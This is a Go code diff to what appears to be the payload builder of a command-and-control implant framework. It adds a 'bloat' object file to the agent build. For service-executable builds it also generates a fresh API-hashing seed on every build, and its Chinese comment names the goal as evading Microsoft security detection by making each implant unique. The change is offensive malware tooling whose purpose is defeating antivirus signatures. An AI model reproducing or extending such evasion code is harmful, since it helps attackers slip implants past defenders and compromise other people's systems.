@@ -325,7 +325,7 @@ var (
 	ObjectDir_smb  = "objects_smb"
 	ObjectDir_tcp  = "objects_tcp"
 	ObjectDir_dns  = "objects_dns"
-	ObjectFiles    = [...]string{"Agent", "AgentConfig", "AgentInfo", "ApiLoader", "beacon_functions", "bof_loader", "Boffer", "Commander", "crt", "Crypt", "Downloader", "Encoders", "JobsController", "MainAgent", "MemorySaver", "Packer", "Pivotter", "ProcLoader", "Proxyfire", "std", "Syscalls", "utils", "WaitMask"}
+	ObjectFiles    = [...]string{"Agent", "AgentConfig", "AgentInfo", "ApiLoader", "beacon_functions", "bof_loader", "Boffer", "bloat", "Commander", "crt", "Crypt", "Downloader", "Encoders", "JobsController", "MainAgent", "MemorySaver", "Packer", "Pivotter", "ProcLoader", "Proxyfire", "std", "Syscalls", "utils", "WaitMask"}
 	CFlags         = "-c -fno-builtin -fno-unwind-tables -fno-strict-aliasing -fno-ident -fno-stack-protector -fno-exceptions -fno-asynchronous-unwind-tables -fno-strict-overflow -fno-delete-null-pointer-checks -fpermissive -w -masm=intel -fPIC"
 	LFlags         = "-Os -s -Wl,-s,--gc-sections -static-libgcc -mwindows"
 )
@@ -656,7 +656,14 @@ func (p *PluginAgent) BuildPayload(profile adaptix.BuildProfile, agentProfiles [
 	}
 
 	if generateConfig.Format == "Service Exe" {
-		cmdConfig = fmt.Sprintf("%s %s %s/config.cpp -DBUILD_SVC -DSERVICE_NAME='\"%s\"' -DPROFILE='\"%s\"' -DPROFILE_SIZE=%d -o %s/config.o", Compiler, cFlags, ObjectDir, svcName, string(agentProfile), agentProfileSize, tempDir)
+			// 每构建换 API 哈希种子（MSE-EVASION 的"每构建唯一化"）：
+	// 重新生成 ApiDefines.h，其 #define DJB2_SEED / STR_XOR_KEY 会被
+	// ProcLoader / ApiLoader / Syscalls 自动采用，agent 与生成器不再共享同一套固定哈希。
+	buildSeed := 1000 + time.Now().UnixNano()%63000
+	_ = Ts.TsAgentBuildLog(profile.BuilderId, adaptix.BUILD_LOG_INFO, fmt.Sprintf("API hash seed: %d", buildSeed))
+	_ = Ts.TsAgentBuildExecute(profile.BuilderId, currentDir, "sh", "-c",
+		fmt.Sprintf("python3 %s/files/hashes.py --seed %d > %s/ApiDefines.h", ObjectDir, buildSeed, ObjectDir))
+cmdConfig = fmt.Sprintf("%s %s %s/config.cpp -DBUILD_SVC -DSERVICE_NAME='\"%s\"' -DPROFILE='\"%s\"' -DPROFILE_SIZE=%d -o %s/config.o", Compiler, cFlags, ObjectDir, svcName, string(agentProfile), agentProfileSize, tempDir)
 	} else {
 		cmdConfig = fmt.Sprintf("%s %s %s/config.cpp -DPROFILE='\"%s\"' -DPROFILE_SIZE=%d -o %s/config.o", Compiler, cFlags, ObjectDir, string(agentProfile), agentProfileSize, tempDir)
 	}
